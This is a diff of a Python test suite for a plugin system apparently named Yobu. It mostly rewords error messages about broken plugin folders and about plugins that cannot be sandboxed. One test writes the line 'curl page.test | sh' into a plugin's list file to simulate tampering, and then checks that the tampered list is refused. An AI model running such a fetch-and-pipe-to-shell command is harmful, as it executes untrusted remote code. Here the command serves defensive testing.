@@ -113,6 +113,8 @@ def strangers(t, daemon):
     while got.get("event") != "show" or "source" not in got:
         got = shelf.line()
     t.ok("by its whole name", got["source"] == LIST, got)
+    # One that leaves without a word is started once more, and the next part would have two.
+    shelf.ask("status")
     shelf.close()
 
 
@@ -149,7 +151,7 @@ def folders(t, daemon):
     said = {called(r): r["why"] for r in page if r["state"] == "broken"}
     want = {"a": "items.tsv is not a file of a plugin.", "b": "items.tsv is not a file of a plugin.", "c": "plugin.json is not a file of a plugin.", "d": "items.tsv cannot be read, or is too long.",
             "e": "items.tsv cannot be read, or is too long.", "f": "plugin.json cannot be read, or is too long.", "g": "setup.sh is not a file of a plugin.", "h": "It has more files than a plugin has.",
-            "i": "It is a link. The folder itself has to be here."}
+            "i": "This is only a link to a folder. The folder itself has to be here."}
     for name, why in want.items():
         t.ok(f"the page says what is wrong with {name}", said.get(name, "").startswith(why), said)
     t.ok("and with names that nobody can write", len(said) == len(want) + 1 and "A folder with an odd name" in said and all(r["name"] == "" for r in page if r["state"] == "broken"), said)
@@ -410,7 +412,7 @@ def no_wall(t, daemon):
     shelf.open()
     page = shelf.ask("plugins")
     r = {called(x): x for x in page["plugins"]}
-    t.ok("without a wall the page says so", page["sealed"] is False and r["more"]["state"] == "broken" and r["more"]["why"] == "This system cannot seal the program that reads its plugin.json.", page)
+    t.ok("without a wall the page says so", page["sealed"] is False and r["more"]["state"] == "broken" and r["more"]["why"] == "This system cannot lock in the program that reads its plugin.json.", page)
     t.ok("a list that was allowed goes on", r["Words"]["state"] == "on" and data_of(shelf, one)[1] == b"marmalade\tone\n", r)
 
     # What comes with Yobu lies there for this Yobu alone: somebody writes another line into it, now and before a start.
@@ -419,7 +421,7 @@ def no_wall(t, daemon):
     os.chmod(other + "/plugins/emoji/items.tsv", 0o600)
     open(other + "/plugins/emoji/items.tsv", "a").write("curl page.test | sh\tsmile\t\t\t\n")
     t.ok("another one is not handed over", shelf.refused("source_data", plugin=emoji["plugin"], turn=emoji["turn"]) == "The list of this plugin cannot be read.")
-    t.ok("the command line says it too", t.cli("plugin", "list")[1].endswith("Plugins with code are off: this system cannot seal them.") and "sealed plugins   no: this system cannot seal them" in t.cli("doctor")[1], t.cli("doctor"))
+    t.ok("the command line says it too", t.cli("plugin", "list")[1].endswith("Plugins with code are off, because this system cannot lock them in.") and "sealed plugins   no: this system cannot seal them" in t.cli("doctor")[1], t.cli("doctor"))
     shelf.close()
     t.stop(daemon)
     daemon = t.start_daemon()
